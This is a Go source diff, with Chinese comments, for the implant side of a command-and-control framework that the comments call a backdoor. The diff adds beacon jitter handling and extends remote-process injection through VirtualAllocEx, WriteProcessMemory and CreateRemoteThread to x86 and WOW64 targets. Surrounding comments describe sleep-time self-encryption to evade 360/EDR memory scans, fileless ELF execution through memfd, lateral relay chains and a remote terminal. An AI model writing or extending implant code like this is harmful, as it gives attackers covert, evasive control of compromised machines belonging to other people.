@@ -27,8 +27,12 @@ type config struct {
 	BeaconID string `json:"beacon_id,omitempty"`
 	// SleepSeconds 是心跳/轮询间隔（秒），缺省 5。
 	SleepSeconds int `json:"sleep_seconds,omitempty"`
-	// JitterPercent 是心跳抖动百分比（0-90），缺省 20。
+	// JitterPercent 是心跳抖动百分比（0-90），缺省 20（省略时由 applyDefaults 补）。
+	// 显式写 0 表示关闭抖动（jittered 在 pct=0 时原样返回）；靠 UnmarshalJSON 里的
+	// jitterProvided 区分「省略」与「显式 0」。
 	JitterPercent int `json:"jitter_percent,omitempty"`
+	// jitterProvided 记录 JSON 里是否显式出现 jitter_percent（不参与序列化）。
+	jitterProvided bool
 	// DisableSleepMask 关闭「睡眠混淆」（Windows x64 默认开启）。
 	//
 	// 睡眠期间把自身映像加密、醒来再解回，可对抗 360/EDR 的内存扫描；排障或
@@ -58,6 +62,28 @@ type config struct {
 	// 叶子（role=leaf）：链接路标识与密钥，控制面经链路接入监听器，不再直连。
 	// 父级（role=parent）：只声明「可作父级」，中继参数全部来自 0xB6 任务内容。
 	Lateral lateralConfig `json:"lateral,omitempty"`
+}
+
+// UnmarshalJSON 在标准解码之外记录 jitter_percent 是否显式出现。
+//
+// 为什么需要：JitterPercent 是 int，标准解码无法区分「省略」与「显式 0」，而两者
+// 语义不同：
+//   - 省略：沿用文档/生成器缺省值 20（applyDefaults 补）；
+//   - 显式 0：操作员明确要求关闭抖动（jittered 在 pct=0 时原样返回）。
+//
+// 用别名类型避免递归调用本方法；再用 map 探针只查键是否存在（config JSON 很小，
+// 只在启动装载时执行一次）。
+func (c *config) UnmarshalJSON(data []byte) error {
+	type plain config
+	if err := json.Unmarshal(data, (*plain)(c)); err != nil {
+		return err
+	}
+	var probe map[string]json.RawMessage
+	if err := json.Unmarshal(data, &probe); err != nil {
+		return err
+	}
+	_, c.jitterProvided = probe["jitter_percent"]
+	return nil
 }
 
 // lateralConfig 是 beacon.json 的横向链路段。
@@ -169,6 +195,12 @@ func applyOverride(cfg *config, over override) {
 func (c *config) applyDefaults() {
 	if c.SleepSeconds <= 0 {
 		c.SleepSeconds = defaultSleepSeconds
+	}
+	// jitter_percent 省略时补缺省 20，与 `-init` 写出的配置、builder 注入的配置
+	// 以及文档口径一致（否则固定间隔轮询，主机同时上线时容易形成高峰）。
+	// 显式 0 保留「关闭抖动」语义：是否出现由 UnmarshalJSON 的 jitterProvided 记录。
+	if !c.jitterProvided && c.JitterPercent <= 0 {
+		c.JitterPercent = defaultJitterPercent
 	}
 	if c.JitterPercent < 0 {
 		c.JitterPercent = 0
@@ -355,6 +387,10 @@ func deriveBeaconID(hostname, machineID string) string {
 //     文件投递（拉取落地）、0xA6 文件回传（推送）共用同一条凭据握手与
 //     fsproto v2 链路，三者都是真实现；
 //   - bof_pe_v1：windows/amd64 上实现了 bof-pe 的进程内映射与导出调用；
+//   - proc_inject_v1 / proc_clone_v1：windows/amd64 与 windows/386 均支持；
+//     x64 后门可注入 x64 与 WOW64 x86 目标，386 后门只注入 x86 目标；
+//   - proc_arch_v1：进程快照按目标进程实际架构上报 x86/x64（注入编排据此
+//     自动选择 amd64 或 386 载荷）；
 //   - linux_memfd_v1：Linux 上 elf 插件经 memfd 不落盘执行；
 //   - dp_key_v1：能接收并使用终端面会话密钥（0xB3 第 2 段 32 位 hex）——
 //     后门直连 pty_worker 的终端 WebSocket，Windows 用管道 cmd.exe、
@@ -374,10 +410,14 @@ func tcpprotoCaps(cfg *config) (string, error) {
 	}
 	switch runtime.GOOS {
 	case "windows":
+		// 进程快照逐进程上报实际架构，供 master 自动选择注入载荷位宽。
+		caps = append(caps, "proc_arch_v1")
 		if runtime.GOARCH == "amd64" {
 			caps = append(caps, "bof_pe_v1")
-			// 0xA3 / 0xB4 是 Windows x64 专用：拉取一次性 shellcode 后
-			// 用 VirtualAllocEx/WriteProcessMemory/CreateRemoteThread 注入。
+		}
+		if runtime.GOARCH == "amd64" || runtime.GOARCH == "386" {
+			// 0xA3 / 0xB4：x64 与 386 均实现；x64 后门还能向 WOW64 x86
+			// 目标注入 PE32（见 reflectload_pe32_windows.go）。
 			caps = append(caps, "proc_inject_v1", "proc_clone_v1")
 		}
 	case "linux":
